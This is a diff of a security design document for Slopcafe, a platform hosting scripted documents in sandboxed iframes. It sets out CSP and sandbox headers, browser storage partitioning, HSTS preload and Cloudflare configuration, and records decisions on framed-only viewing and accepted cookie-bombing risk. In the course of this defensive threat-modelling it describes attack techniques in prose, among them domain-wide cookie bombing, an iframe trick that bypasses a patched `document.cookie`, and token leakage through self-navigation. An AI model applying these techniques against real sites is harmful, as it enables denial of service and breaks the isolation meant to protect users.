+     still triggers `Sec-Fetch-Dest: iframe`. `frame-ancestors https://slopcafe.com`
+     is what guarantees only Slopcafe's own viewer (carrying exact `frame-src`
+     and no `message` listener) may render the frame. *(Note: `Sec-Fetch-Dest`
+     is a browser-navigation wall, not an auth check — private docs are still
+     gated by `?t=` + D1 existence/revocation.)*
+  3. **Why HTTP CSP `sandbox` is STILL kept as defense in depth (and must match
+     the iframe attribute):** Even though top-level standalone browsing is no
+     longer a supported mode, keeping the matching HTTP CSP `sandbox` directive
+     on content-origin `/raw` responses remains valuable defense in depth for
+     two concrete reasons:
+     - *Shell/header drift & stale-shell fail-safe:* A document's effective
+       sandbox is the *intersection of permissions* across `<iframe sandbox="…">`
+       and HTTP `Content-Security-Policy: sandbox …`. Emitting HTTP CSP
+       `sandbox` means the byte surface self-enforces its own sandbox even if a
+       future shell bug drops or loosens `<iframe sandbox>`, and a stale shell
+       framing a version whose profile changed fails safe to the stricter
+       intersection (conversely, live scripted responses must keep
+       `allow-same-origin` in HTTP CSP `sandbox` so the intersection does not
+       strip it and break `localStorage`/`IndexedDB`).
+     - *Non-standard client / edge fallback:* If a content response were ever
+       rendered outside the shell (e.g., an unusual client, WebView, or proxy
+       quirk), HTTP CSP `sandbox` still enforces opaque origin on static docs
+       and blocks popups, modals, forms, and downloads on scripted docs.
 - **Scripted `RAW_CSP` directives (derived from the served version's profile):**
   Under `default-src 'none'` with no `script-src`, browsers block all script
   execution even when `allow-scripts` is set. For **scripted versions only**
@@ -1168,12 +1303,12 @@ byte-identical to today's static strings when `CONTENT_ORIGIN` is unset):
     then `default-src`. Without explicit `worker-src 'none'` and `child-src
     'none'`, setting `script-src` silently hands worker governance to
     `script-src` — not `default-src` — so adding `'self'`, `blob:`, or a CDN
-    under Decision #5 would silently allow Web Workers and Service Workers (and
-    a registered Service Worker on `<docid>.slopcafe.tech` would outlive revoke
-    and intercept every future `?t=` token!). Belt-and-suspenders at the HTTP
-    layer: content hosts **never** serve a JavaScript MIME type (`text/html;
-    charset=utf-8` + `nosniff` only) and return opaque `404` for any request
-    carrying a `Service-Worker` header (§4.2);
+    under open decision #1 would silently allow Web Workers and Service Workers
+    (and a registered Service Worker on `<docid>.slopcafe.tech` would outlive
+    revoke and intercept every future `?t=` token!). Belt-and-suspenders at the
+    HTTP layer: content hosts **never** serve a JavaScript MIME type
+    (`text/html; charset=utf-8` + `nosniff` only) and return opaque `404` for
+    any request carrying a `Service-Worker` header (§4.2);
   - adds explicit `connect-src 'none'` (blocking `fetch()`, `XMLHttpRequest`,
     `WebSocket`, `EventSource`, and `navigator.sendBeacon()` — **not** total
     exfiltration; see §14 for residual channels) — or Kyle's chosen network
@@ -1184,18 +1319,19 @@ byte-identical to today's static strings when `CONTENT_ORIGIN` is unset):
   - **drops `'self'` from `img-src` and `font-src`** (`img-src data:; font-src
     data:`) so scripted versions cannot issue subresource requests back to
     `<docid>.slopcafe.tech`;
-  - sets `sandbox allow-scripts allow-same-origin` on live scripted `/raw`
-    (no `allow-popups*` in v1) and `sandbox allow-scripts` (no
+  - sets defense-in-depth `sandbox allow-scripts allow-same-origin` on live
+    scripted `/raw` (no `allow-popups*` in v1) and `sandbox allow-scripts` (no
     `allow-same-origin`) by default on `/d/:id/v/:n/raw`.
   Static versions **never** receive `script-src` or `allow-same-origin` even in
   multi-origin mode.
-- **Additional hardening headers on every content `/raw` response:**
+- **Additional hardening headers on every content `/raw` response (kept for
+  framed defense in depth):**
   Alongside `COMMON_HEADERS` (`Cache-Control: no-store`, `Referrer-Policy:
   no-referrer`, `X-Content-Type-Options: nosniff`, `X-Robots-Tag: noindex`),
   every content-origin `/raw` response emits:
   - `Permissions-Policy: camera=(), microphone=(), geolocation=(), payment=(), usb=(), bluetooth=(), display-capture=(), publickey-credentials-get=(), browsing-topics=()`
-    (deny-all — prevents a top-level or framed scripted doc from prompting for
-    camera, microphone, geolocation, or hardware APIs);
+    (deny-all — prevents a framed scripted doc from prompting for camera,
+    microphone, geolocation, or hardware APIs);
   - `Origin-Agent-Cluster: ?1` (hints process/agent-cluster isolation per
     `<docid>.slopcafe.tech` origin rather than sharing across `*.slopcafe.tech`);
   - `Cross-Origin-Resource-Policy: same-origin` (blocks cross-origin subresource
@@ -1256,10 +1392,11 @@ When scripts are enabled for a served version (rung 3 on, served version's
      registrable domains), `window.frameElement` returns `null` and
      `window.parent.document` throws `SecurityError`. The scripted document
      **cannot** access the shell DOM or strip its own `sandbox` attribute.
-  2. **Unique to this single document:** `<docid>` is a lossless encoding of
-     this document's 128-bit `public_id`, and `withContentOrigin` +
-     `contentHandler` refuse to serve any other document on this host
-     (`id === hostPublicId`). No other document shares its origin, DOM,
+  2. **Unique to this single document:** `<docid>` is a keyed one-way HMAC
+     label (`docOriginLabel`, 128 bits) of this document's `public_id`, and
+     `withContentOrigin` + `contentHandler` refuse to serve any other document
+     on this host (`timingSafeEqual(hostLabel, docOriginLabel(id,
+     ORIGIN_LABEL_KEY))`). No other document shares its origin, DOM,
      `localStorage`, or `IndexedDB`.
   3. **Holds zero app credentials:** `awh_session` and `awh_csrf` are host-only
      cookies on `slopcafe.com` and structurally cannot cross to
@@ -1296,7 +1433,7 @@ When scripts are enabled for a served version (rung 3 on, served version's
   (`src/serve-shell.ts`) and `Cross-Origin-Opener-Policy: same-origin` on
   app-origin HTML (`/login`, `/authorize`, `/admin/console/*`, `/d/:id/manage`,
   shells).
-  **UX consequence (Decision #6):** Because scripted frames omit `allow-popups`
+  **UX consequence (open decision #2):** Because scripted frames omit `allow-popups`
   *and* `SHELL_CSP`'s exact `frame-src https://<docid>.slopcafe.tech` blocks
   in-frame navigation to any other origin (including `/s/*` redirects back to
   `slopcafe.com`), **scripted documents have no working clickable links at all
@@ -1326,9 +1463,9 @@ When scripts are enabled for a served version (rung 3 on, served version's
     collapse key** (alongside `source_sha256`, `sanitizer_v`, `source_format`,
     title, description, tags, slug), so re-pushing identical source `S` under a
     different profile writes a new version rather than collapsing.
-  - Who may select the scripted profile (**operator-only is a required security
-    condition** while `slopcafe.tech` is off the PSL, like
-    `visibility`/`promote`) is tracked under open decisions #1 and #7.
+  - Who may select the scripted profile (standing requirement: **operator-only**
+    while `slopcafe.tech` is off the PSL, like `visibility`/`promote`; still
+    under discussion for a later round) is tracked under open decision #3.
 - **Authoring/sanitizer layer (issue #3):** widening the Rust/WASM sanitizer
   allowlist for scripted versions — `<script>`, interactive elements like
   `<button>`/`<input>`/`<select>`/`<textarea>`/`<canvas>`/`<dialog>`, while
@@ -1394,106 +1531,81 @@ particular has eviction rules that shape user expectations.
 
 ### 10.2 Browser partitioning of third-party iframe storage
 
-When a user opens `https://slopcafe.com/d/:id` (or `/s/:slug` or `/`), the
-top-level site is `slopcafe.com` and the embedded iframe is
+Because **every** document opens inside the `slopcafe.com` viewer (no
+standalone top-level mode, Round 5 decision), the top-level site is always
+`slopcafe.com` and the embedded iframe is always
 `https://<docid>.slopcafe.tech` — a **cross-site (third-party) iframe**.
 
 All three major browser engines (**Chrome**, **Firefox**, **Safari**) implement
-**Storage Partitioning (double-keying)**: `localStorage` and `IndexedDB` inside
-a third-party iframe are keyed by `(top-level site, frame origin)`:
+**Storage Partitioning (double-keying)**, keying `localStorage` and `IndexedDB`
+by `(top-level site, frame origin)`:
 
 ```
-Framed in Slopcafe shell:  partition = (https://slopcafe.com,             https://<docid>.slopcafe.tech)
-Opened directly top-level: partition = (https://<docid>.slopcafe.tech,    https://<docid>.slopcafe.tech)
+Every document in Slopcafe viewer: partition = (https://slopcafe.com, https://<docid>.slopcafe.tech)
 ```
 
-Three practical consequences follow directly from partitioning:
+Three practical consequences follow directly from framed-only partitioning:
 
-1. **Chrome and Firefox persist framed storage reliably across visits (subject
-   to 3P-cookie settings):** Because Slopcafe's shells always live on
-   `https://slopcafe.com` (whether visited via `/d/:id`, `/s/:slug`, or `/`),
-   returning to the document hits the exact same partition key
-   `(https://slopcafe.com, https://<docid>.slopcafe.tech)`. In standard Chrome
-   and Firefox profiles, partitioned `localStorage` and `IndexedDB` **persist
-   across browser restarts** until the user clears site data or hits
-   storage-pressure eviction. *(Caveat: Chrome with "Block third-party cookies"
-   enabled throws `SecurityError` on cross-site iframe storage access; scripted
-   docs must handle that gracefully with `try/catch` + in-memory fallback, §10.1.)*
-2. **Framed and top-level views do NOT share storage:** Because their partition
-   keys differ, state saved while viewing `https://slopcafe.com/d/:id` is
-   invisible if the user later opens `https://<docid>.slopcafe.tech/d/:id/raw`
-   directly at top level (and vice versa). Users should pick one mode
-   consistently for a given tool.
-3. **Framed state is permanently tied to `APP_ORIGIN`'s registrable site:**
-   Because the outer partition key is `slopcafe.com`, changing `APP_ORIGIN` to a
-   different registrable domain later (e.g., migrating `slopcafe.com` to a new
-   domain) orphans all framed `localStorage`/`IndexedDB` state for every
-   visitor. (Similarly, under Decision #3's keyed HMAC label, rotating
-   `ORIGIN_LABEL_KEY` changes the inner origin and orphans both framed and
-   standalone state.)
+1. **One consistent storage bucket — no framed-vs-standalone split:** Whether a
+   user opens a document via `/d/:id`, `/s/:slug`, or `/`, it always loads in
+   the exact same partition `(https://slopcafe.com,
+   https://<docid>.slopcafe.tech)`. State never disappears because a user
+   switched between viewer and standalone tabs.
+2. **Chrome and Firefox persist framed storage reliably across visits (subject
+   to 3P-cookie settings):** In standard Chrome and Firefox profiles,
+   partitioned `localStorage` and `IndexedDB` **persist across browser restarts**
+   until the user clears site data or hits storage-pressure eviction. *(Caveat:
+   Chrome with "Block third-party cookies" enabled throws `SecurityError` on
+   cross-site iframe storage access; scripted docs must handle that gracefully
+   with `try/catch` + in-memory fallback, §10.1.)*
+3. **Framed state is permanently tied to `APP_ORIGIN`'s site and
+   `ORIGIN_LABEL_KEY`:** Because the outer partition key is `slopcafe.com` and
+   the inner origin is derived from `ORIGIN_LABEL_KEY`, migrating `APP_ORIGIN`
+   to a different registrable domain or rotating `ORIGIN_LABEL_KEY` later would
+   orphan all saved `localStorage`/`IndexedDB` state for every visitor.
 
-### 10.3 Safari (WebKit) eviction & ephemeral third-party behavior
+### 10.3 Safari (WebKit) ephemeral third-party iframe storage
 
-Safari (macOS, iOS, and iPadOS — all iOS browsers use WebKit) applies two
-stricter policies beyond standard partitioning:
+Safari (macOS, iOS, and iPadOS — all iOS browsers use WebKit) applies a
+stricter policy to third-party iframe storage beyond standard partitioning:
 
-1. **Framed (third-party) storage is ephemeral across browser restarts:**
-   In WebKit, third-party iframe `localStorage` and `IndexedDB` are not only
-   partitioned by top-level site — they are also treated as **ephemeral**
-   (typically cleared when Safari quits / the browsing session terminates). A
-   scripted tool opened framed inside `https://slopcafe.com/d/:id` on Safari can
-   save and read state during the active session, **but should not be expected
-   to survive quitting and relaunching Safari**.
-2. **Top-level (first-party) storage has a 7-day ITP inactivity cap — scoped
-   per registrable domain (`slopcafe.tech`), NOT per origin:**
-   When opened directly at top level (`https://<docid>.slopcafe.tech/d/:id/raw`),
-   the document is first-party and its `localStorage`/`IndexedDB` **survives
-   Safari restarts** — subject to WebKit Intelligent Tracking Prevention's
-   **7-day cap on script-writable storage**. Crucially, WebKit tracks ITP
-   inactivity **per registrable domain (eTLD+1 = `slopcafe.tech`)**, not per
-   individual `<docid>.slopcafe.tech` origin:
-   - Interacting (click, tap, or keyboard input) with *any* top-level
-     `*.slopcafe.tech` document resets the 7-day clock for **all** of them.
-   - Conversely, going **7 days of active Safari use** without direct user
-     interaction on *any* `*.slopcafe.tech` top-level page deletes all
-     script-writable storage (`localStorage`, `IndexedDB`, `document.cookie`,
-     caches) across `*.slopcafe.tech`.
-   *(On iOS/iPadOS, sites added to the Home Screen as a PWA maintain an
-   independent interaction counter exempt from tab-based ITP eviction while
-   used.)*
+- **Framed (third-party) storage is ephemeral across browser restarts:** In
+  WebKit, third-party iframe `localStorage` and `IndexedDB` are not only
+  partitioned by top-level site — they are also treated as **ephemeral**
+  (typically cleared when Safari quits / the browsing session terminates). A
+  scripted tool opened inside `https://slopcafe.com/d/:id` on Safari can save
+  and read state during the active session, **but should not be expected to
+  survive quitting and relaunching Safari**.
+- **Accepted trade-off of framed-only delivery:** Because standalone top-level
+  navigation to `<docid>.slopcafe.tech` is intentionally disabled for all
+  documents (closing top-level self-navigation exfiltration and phishing),
+  Safari users do not have a first-party `*.slopcafe.tech` storage bucket.
+  Durable scripted tools handle Safari restarts cleanly via copy/paste JSON
+  export/import (§10.4).
 
-### 10.4 Expected UX: framed (`slopcafe.com`) vs. top-level (`<docid>.slopcafe.tech`)
+### 10.4 Expected browser UX (framed-only viewer)
 
-| Dimension | Framed in shell (`https://slopcafe.com/d/:id` or `/s/:slug`) | Top-level standalone (`https://<docid>.slopcafe.tech/d/:id/raw`) |
-|---|---|---|
-| **URL & chrome** | Friendly/canonical URL, shell header, "Scripted document" badge, Manage link | Unguessable subdomain URL, full viewport, no shell chrome |
-| **Security posture** | `sandbox="allow-scripts allow-same-origin"` (iframe + CSP), `connect-src 'none'`, no popups, **and `SHELL_CSP` exact `frame-src` blocks self-navigation** | Same HTTP CSP `sandbox` + `connect-src 'none'`, **but NO `frame-src` — script can navigate itself anywhere (`location = …`), bypassing `connect-src 'none'`** (§8, §14) |
-| **Private scripted docs (Decision #2)** | Supported (recommended as **framed-only** via `Sec-Fetch-Dest: iframe`) | **Blocked by default for private scripted docs** (recommended in Decision #2) because top-level self-navigation leaks doc content, typed input, and `?t=` |
-| **Chrome / Firefox persistence** | **Persists across restarts** in `(slopcafe.com, <docid>.slopcafe.tech)` partition (requires `try/catch` for 3P-cookie-blocked Chrome) | **Persists across restarts** in first-party `<docid>.slopcafe.tech` bucket |
-| **Safari persistence** | **Session/ephemeral** — may clear when Safari quits | **Persists across restarts**, subject to Safari's **7-day ITP inactivity cap (per registrable domain `slopcafe.tech`)** |
-| **Storage sharing between modes** | **Separate bucket** from top-level (and permanently tied to `APP_ORIGIN` site) | **Separate bucket** from framed |
-| **Private doc reload** | Seamless: reloading `slopcafe.com/d/:id` re-mints `?t=` transparently | Only reachable if Kyle chooses Decision #2's alternative (`?t=` expires after ~5 min; re-open via `slopcafe.com/d/:id`) |
+| Browser engine | Storage partition | Persistence across restarts | Notes |
+|---|---|---|---|
+| **Chrome / Edge / Chromium** | `(https://slopcafe.com, https://<docid>.slopcafe.tech)` | **Persists across restarts** (standard profiles) | Profiles with "Block third-party cookies" throw `SecurityError` on storage access — wrap reads/writes in `try/catch` with in-memory fallback (§10.1). |
+| **Firefox** | `(https://slopcafe.com, https://<docid>.slopcafe.tech)` | **Persists across restarts** (Total Cookie Protection partitions per top-level site) | Same `try/catch` discipline handles strict privacy modes. |
+| **Safari (macOS / iOS / iPadOS)** | `(https://slopcafe.com, https://<docid>.slopcafe.tech)` | **Session / ephemeral** — may clear when Safari quits | Active-session storage works; use copy/paste JSON export/import for state that must survive Safari restarts. |
 
 **UX and authoring recommendations:**
 
-- **Keep private scripted docs framed-only; allow standalone top-level for
-  public scripted docs only (Decision #2 recommended):** Because CSP
-  `navigate-to` has zero browser support and `sandbox` always allows
-  self-navigation, only the shell's exact `frame-src` stops a scripted doc from
-  navigating away with its content and `?t=` token. Offering "Open standalone"
-  (or direct top-level `/raw`) only for **public** scripted docs preserves
-  Safari first-party persistence for public tools while protecting private docs'
-  content and `?t=` tokens. *(If Kyle wants Safari cross-restart persistence for
-  private scripted tools, Decision #2 lays out the explicit trade-off to accept
-  top-level self-navigation under operator-only gating.)*
+- **All documents open in the `slopcafe.com` viewer:** Friendly/canonical URL
+  (`/d/:id`, `/s/:slug`, or `/`), shell header, visible "Scripted document"
+  badge, Manage link, seamless `?t=` re-mint on reload for private docs, and
+  `SHELL_CSP`'s exact `frame-src` blocking self-navigation on every document.
+  There is no "Open standalone" link.
 - **Defensive storage wrapper + export/import for durable tools:** Authoring
   guidance (`skills/publishing.md` in PR 5) should instruct scripted tools to:
   (a) wrap every `localStorage`/`IndexedDB` access in `try/catch` with an
   in-memory fallback (handles Chrome with 3P cookies blocked and opaque
   `/d/:id/v/:n` previews), and (b) include a simple copy/paste JSON
   export/import control (works locally under `connect-src 'none'` with zero
-  network calls, protecting against Safari's ephemeral framed storage / 7-day
-  cap and user cache clears).
+  network calls, protecting against Safari's ephemeral framed storage and user
+  cache clears).
 
 ## 11. Boundaries & surface interactions (cookies, PSL, REST/CORS, MCP, MCP Apps)
 
@@ -1531,16 +1643,17 @@ registrable domain, while Cloudflare's edge enforces a **128 KB total HTTP
 request header limit** (raised from the historical 32 KB total / 16 KB
 per-header cap). Writing ~35–180 oversized `Domain=slopcafe.tech` cookies blows
 past Cloudflare's 128 KB edge limit. Every subsequent request from that browser
-to **any** `*.slopcafe.tech` host — including **static** documents if Decision
-#9 moves them onto `*.slopcafe.tech` — carries that oversized `Cookie:` header
-and is rejected at Cloudflare's edge (HTTP `400`/`413`/`431`) before the Worker
-runs. *(Note: in a cross-site iframe, browsers that block unpartitioned
+to **any** `*.slopcafe.tech` host — including **static** documents once moved
+onto `*.slopcafe.tech` (open decision #5) — carries that oversized `Cookie:`
+header and is rejected at Cloudflare's edge (HTTP `400`/`413`/`431`) before the
+Worker runs. *(Note: in a cross-site iframe, browsers that block unpartitioned
 third-party cookies — Safari ITP, Firefox Total Cookie Protection, Chrome with
 3P cookies blocked — restrict or partition cross-site `document.cookie` writes,
 and CHIPS `Partitioned` cookies require `__Host-` host-only cookies with no
-`Domain` attribute. However, in default Chrome profiles or whenever a scripted
-doc is opened top-level, `Domain=slopcafe.tech` writes directly to the
-unpartitioned jar and breaks every `*.slopcafe.tech` host in that browser.)*
+`Domain` attribute. However, in default Chrome profiles — where third-party
+cookies remain permitted — a framed scripted doc's `Domain=slopcafe.tech`
+writes directly to the unpartitioned jar and breaks every `*.slopcafe.tech`
+host in that browser.)*
 
 **Why the Public Suffix List (PSL) is NOT a realistic fix for SOLO:**
 Adding `slopcafe.tech` to the PSL Private section would make browsers reject
@@ -1558,10 +1671,9 @@ non-PSL mitigations honestly instead:
 | Mitigation | What it actually does (verified against primary docs) | Honest limitation / trade-off |
 |---|---|---|
 | **1. Cloudflare Request Header Transform Rule (`Remove Cookie`)** | Can strip the entire `Cookie` header from incoming requests before they reach the Worker (good hygiene for logs/compute on normal requests). | **Does NOT stop >128 KB cookie bombing.** Cloudflare enforces its 128 KB edge request header size limit during initial HTTP parsing **before** the Ruleset Engine / Transform Rules / Workers run. Test exact threshold & status code on staging. |
-| **2. JS prelude neutering `Document.prototype.cookie` & `window.cookieStore`** | Worker prepends a tiny inline `<script>` defining non-configurable no-op accessors on `Document.prototype.cookie` and deleting `window.cookieStore` before document HTML runs. Stops *accidental* cookie writes (e.g., an LLM reaching for `document.cookie` instead of `localStorage`). | **NOT adversarial containment.** Even under `frame-src 'none'`, a hostile script can call `document.createElement("iframe")` and append it: the synchronous initial `about:blank` document inherits `<docA>.slopcafe.tech`'s origin with a **brand-new, untouched** `contentWindow.Document.prototype.cookie` and `cookieStore`. Monkey-patching every DOM element-creation path is bypassable. |
-| **3. Opportunistic `Clear-Site-Data: "cookies"` + manual recovery path** | Whenever a request reaching `contentHandler` carries a non-empty `Cookie` header (under 128 KB), return `Clear-Site-Data: "cookies"`. Per W3C Clear-Site-Data, `"cookies"` clears cookies across the **entire registrable domain `slopcafe.tech`** without touching `localStorage`/`IndexedDB` — automatically self-healing stray/sub-128 KB cookies on the very next load. | **Cannot fire once a cookie bomb exceeds 128 KB** (the edge rejects the request before the Worker runs). *(Staging check: verify whether Cloudflare Custom Error Rules + Response Header Transform Rules can attach `Clear-Site-Data: "cookies"` to edge 400/413/431 responses — likely bypassed on early parser errors, so do not rely on it.)* **Guaranteed manual fallback:** user clears cookies for `slopcafe.tech` in browser site settings (`slopcafe.com` login stays intact because the domains are separate). |
-| **4. Operator-only scripted opt-in (security condition, Decision #1 & #7)** | Only operator-approved versions can ever run scripts on `*.slopcafe.tech`. Turns adversarial cookie bombing from an untrusted-author attack into a rogue/buggy operator-approved script failure. | Does not prevent a buggy or compromised operator-approved script from bombing the user's own browser, nor allow opening scripted writes to untrusted third-party authors. |
-| **5. Architectural blast-radius separation (Decision #1 alternatives)** | **(a)** Keep static docs on `slopcafe.com` (or a third domain) so a `*.slopcafe.tech` cookie bomb cannot break static docs; OR **(b)** default scripted docs to opaque origin (`sandbox="allow-scripts"`, no `allow-same-origin` ⇒ `document.cookie` throws) and reserve `allow-same-origin` for an explicit `"scripted-stateful"` tier. | **(a)** Loses uniform framing, complicates static↔scripted promotion, and keeps app-origin `/raw` browser-reachable for static docs. **(b)** Adds a third script profile (`static` / `scripted` / `scripted-stateful`). |
+| **2. JS prelude freezing `Document.prototype.cookie` & `window.cookieStore` (defense in depth only)** | Worker prepends a tiny inline `<script>` defining non-configurable no-op accessors on `Document.prototype.cookie` and freezing/removing `window.cookieStore` before document HTML runs. Stops *accidental* cookie writes (e.g., an LLM reaching for `document.cookie` instead of `localStorage`). | **Defense in depth only — NOT adversarial containment.** Even under `frame-src 'none'`, a hostile script can call `document.createElement("iframe")` and append it: the synchronous initial `about:blank` document inherits `<docA>.slopcafe.tech`'s origin with a **brand-new, untouched** `contentWindow.Document.prototype.cookie` and `cookieStore`. Monkey-patching every DOM element-creation path is bypassable. |
+| **3. Opportunistic `Clear-Site-Data: "cookies"` + manual recovery path (decided)** | Whenever a request reaching `contentHandler` carries a non-empty `Cookie` header (under 128 KB), return `Clear-Site-Data: "cookies"`. Per W3C Clear-Site-Data, `"cookies"` clears cookies across the **entire registrable domain `slopcafe.tech`** without touching `localStorage`/`IndexedDB` — automatically self-healing stray/sub-128 KB cookies on the very next load. | **Cannot fire once a cookie bomb exceeds 128 KB** (the edge rejects the request before the Worker runs). *(Staging check: verify whether Cloudflare Custom Error Rules + Response Header Transform Rules can attach `Clear-Site-Data: "cookies"` to edge 400/413/431 responses — likely bypassed on early parser errors, so do not rely on it.)* **Guaranteed manual fallback:** user clears cookies for `slopcafe.tech` in browser site settings (`slopcafe.com` login stays intact because the domains are separate). |
+| **4. Operator-only scripted opt-in (open decision #3 — under discussion)** | Only operator-approved versions can ever run scripts on `*.slopcafe.tech`. Turns adversarial cookie bombing from an untrusted-author attack into a rogue/buggy operator-approved script failure. | Does not prevent a buggy or compromised operator-approved script from bombing the user's own browser, nor allow opening scripted writes to untrusted third-party authors. *(Left unchanged from Round 4; Kyle is still discussing this point and a later round will revisit it.)* |
 
 **Additional non-DoS cookie residuals without PSL:** (a) two cooperating
 scripted docs on `<docA>.slopcafe.tech` and `<docB>.slopcafe.tech` within the
@@ -1572,15 +1684,17 @@ parent-domain cookie. Authoring guidance should direct scripted tools to use
 `localStorage`/`IndexedDB` (strictly origin-isolated even without PSL) and
 never rely on `document.cookie`.
 
-**Summary for Kyle (Decision #1):** Cookie bombing by an adversarial
-`allow-same-origin` script cannot be completely closed without PSL. **Recommended
-SOLO v1 posture:** keep scripted opt-in strictly **operator-only as a security
-condition**, emit opportunistic `Clear-Site-Data: "cookies"` on any
-`Cookie`-bearing `*.slopcafe.tech` request that reaches the Worker, optionally
-add the `Document.prototype.cookie` accident-prevention prelude (honestly
-documented as non-adversarial), add a **staging cookie-bomb test**, and accept
-manual `slopcafe.tech` cookie clearing as the recovery path if an edge-limit
-bomb ever occurs.
+**Decided posture (Round 5):** The platform never sets or reads cookies on
+`slopcafe.tech` (never attach Cloudflare Access). Domain-wide cookie bombing
+cannot be completely closed without PSL and is an **accepted, documented
+residual risk**, mitigated with automatic opportunistic
+`Clear-Site-Data: "cookies"` on any `Cookie`-bearing `*.slopcafe.tech` request
+reaching `contentHandler`, manual `slopcafe.tech` cookie clearing as the
+guaranteed fallback above 128 KB (`slopcafe.com` login stays intact), a
+**staging cookie-bomb test**, and an optional prelude freezing
+`Document.prototype.cookie` and `window.cookieStore` strictly as **defense in
+depth** (not adversarial containment). *(Operator-only scripted opt-in remains
+unchanged under open decision #3 while Kyle discusses it further.)*
 
 ### 11.2 Other consumers of rendered `H` (REST/CORS, MCP `read_document`, mobile app, backup & search)
 
@@ -1630,7 +1744,7 @@ writes:
   search, and Vectorize chunk embeddings will not ingest raw JavaScript source.
   *(Trade-off: scripted versions whose visible content is constructed
   dynamically by JS will produce empty or sparse text in `/text`, FTS5,
-  Vectorize, and context packs — see open decision #10.)*
+  Vectorize, and context packs — see open decision #6.)*
 - **Backup & restore (`src/backup.ts`, issue #9):** `POST /admin/restore`
   re-renders every live version's `H` from retained source `S`. Once scripted
   versions exist, `BackupRecordSchema` (`src/contract.ts`) and `src/backup.ts`
@@ -1671,7 +1785,7 @@ If a scripted version's stored `H` reaches `view_document`:
   the authenticated `postMessage` bridge (`ui/open-link`, proxied `tools/call`).
 
 That behavior is both a strong reason to **keep `on*=` attributes stripped** in
-decision #5 (requiring `<script>` + `addEventListener`) and why **scripted
+open decision #1 (requiring `<script>` + `addEventListener`) and why **scripted
 versions must never reach `#doc-fallback`** (nor rely on MCP Apps to execute
 document JS). The `view_document` guardrail lands in **PR 3** (before any door
 can write scripted versions in PR 4): when a requested version's profile is
@@ -1679,7 +1793,7 @@ scripted, `view_document` must either (a) return a metadata-only/degraded state
 telling the template to render a card with "Open on the web"
 (`https://slopcafe.com/d/:id`), or (b) pass the document through the static
 sanitizer before emitting it to `view_document` with a banner noting scripts run
-on the web (Decision #11).
+on the web (open decision #7).
 
 ## 12. wrangler / DNS / TLS (`*.slopcafe.tech` on Cloudflare)
 
@@ -1692,9 +1806,9 @@ preview_urls = false
 routes = [
   { pattern = "slopcafe.com",      custom_domain = true },
   { pattern = "*.slopcafe.tech/*", zone_name = "slopcafe.tech" },
-  # Recommended for HSTS preload (Decision #4): bind bare apex (with proxied
-  # AAAA @ -> 100::) so https://slopcafe.tech answers with the HSTS header
-  # (either opaque 404 from Worker or an HTTPS 302 -> https://slopcafe.com):
+  # Proxied bare apex for HSTS preload (backed by proxied AAAA @ -> 100::):
+  # https://slopcafe.tech returns opaque 404 or HTTPS 302 -> https://slopcafe.com
+  # with Strict-Transport-Security: max-age=31536000; includeSubDomains; preload:
   { pattern = "slopcafe.tech/*",   zone_name = "slopcafe.tech" },
 ]
 ```
@@ -1718,18 +1832,19 @@ and Universal SSL documentation:
     Workers-only proxied routes; fails cleanly if the route is ever detached)
   - **Proxy status:** **Proxied** (orange cloud) — supported on **all Cloudflare
     plans, including the Free plan**.
-  - **Apex record (recommended for HSTS preload, Decision #4):** also create a
-    proxied `AAAA @ → 100::` record for bare `slopcafe.tech`.
+  - **Apex record (required for HSTS preload, decided in Round 5):** also
+    create a proxied `AAAA @ → 100::` record for bare `slopcafe.tech` (matched
+    by the `slopcafe.tech/*` Workers Route above).
 - **Wildcard TLS certificate coverage (verified):** Cloudflare's free
   **Universal SSL** automatically provisions an edge certificate covering both
   the zone apex (`slopcafe.tech`) and **first-level wildcards
   (`*.slopcafe.tech`)**. Because every `<docid>.slopcafe.tech` origin is
-  strictly a **single first-level subdomain** (one 26-char or 27-char `[a-z2-7]`
+  strictly a **single first-level subdomain** (one 26-char `[a-z2-7]` HMAC
   label, never deeper like `a.b.slopcafe.tech`), **Universal SSL covers all
   per-document origins at zero extra cost — no Advanced Certificate Manager
   (ACM) is needed.**
 - **TLS, Always Use HTTPS & HSTS (`includeSubDomains; preload`) on `.tech`
-  (coupled with Decision #4):**
+  (decided in Round 5):**
   Unlike `.dev` or `.app`, `.tech` is **not** on the browser HSTS preload list,
   and proxied Cloudflare zones answer plain `http://` until switched off (see
   [`../cloudflare-setup.md`](../cloudflare-setup.md)). Because `?t=` capability
@@ -1741,18 +1856,20 @@ and Universal SSL documentation:
   includeSubDomains` sent from `https://<docA>.slopcafe.tech` covers
   `<docA>.slopcafe.tech` and `*.<docA>.slopcafe.tech` only — **not** sibling
   `https://<docB>.slopcafe.tech`. Because visitors never normally visit bare
-  `https://slopcafe.tech`, the **only** way to protect arbitrary sibling
-  `<docid>.slopcafe.tech` origins on first visit is submitting `slopcafe.tech`
-  to the browser **HSTS preload list (`hstspreload.org`)**.
-  **`hstspreload.org` apex requirements (verified):** preload submission
-  requires the apex `slopcafe.tech` to: (1) serve a valid HTTPS certificate,
-  (2) redirect `http://slopcafe.tech` → `https://slopcafe.tech` on the **same
-  host first** (never jumping directly to `https://slopcafe.com` in one hop),
-  and (3) return `Strict-Transport-Security: max-age=31536000;
-  includeSubDomains; preload` on `https://slopcafe.tech` (which can then return
-  opaque `404` or an HTTPS `302` → `https://slopcafe.com`). That conflicts with
-  an unrouted apex with no DNS record, so Decision #4 decides apex proxying and
-  HSTS preload together (**proxied apex + HSTS preload recommended**).
+  `https://slopcafe.tech`, protecting arbitrary sibling `<docid>.slopcafe.tech`
+  origins on first visit requires submitting `slopcafe.tech` to the browser
+  **HSTS preload list (`hstspreload.org`)**.
+  **`hstspreload.org` apex configuration (decided, verified):**
+  1. Proxied apex `AAAA @ → 100::` with valid Universal SSL certificate.
+  2. Cloudflare **Always Use HTTPS** redirecting `http://slopcafe.tech` →
+     `https://slopcafe.tech` on the **same host first** (never jumping directly
+     to `https://slopcafe.com` in one hop).
+  3. Zone HSTS returning `Strict-Transport-Security: max-age=31536000;
+     includeSubDomains; preload` on `https://slopcafe.tech` (which returns
+     opaque `404` or an HTTPS `302` → `https://slopcafe.com`, never serving
+     documents or APIs).
+  4. Submit `slopcafe.tech` to **`hstspreload.org`** during PR 2 production
+     rollout.
 - **New-zone defaults & `/cdn-cgi/*` (staging & production provisioning
   checklist — required in PR 2):**
   - **`/cdn-cgi/*` caveat:** Cloudflare serves built-in edge endpoints under
@@ -1773,7 +1890,8 @@ and Universal SSL documentation:
     5. **Cloudflare Access / edge login:** **NEVER enabled** on `slopcafe.tech`
        (would set `CF_Authorization` cookies on the content domain, §11.1).
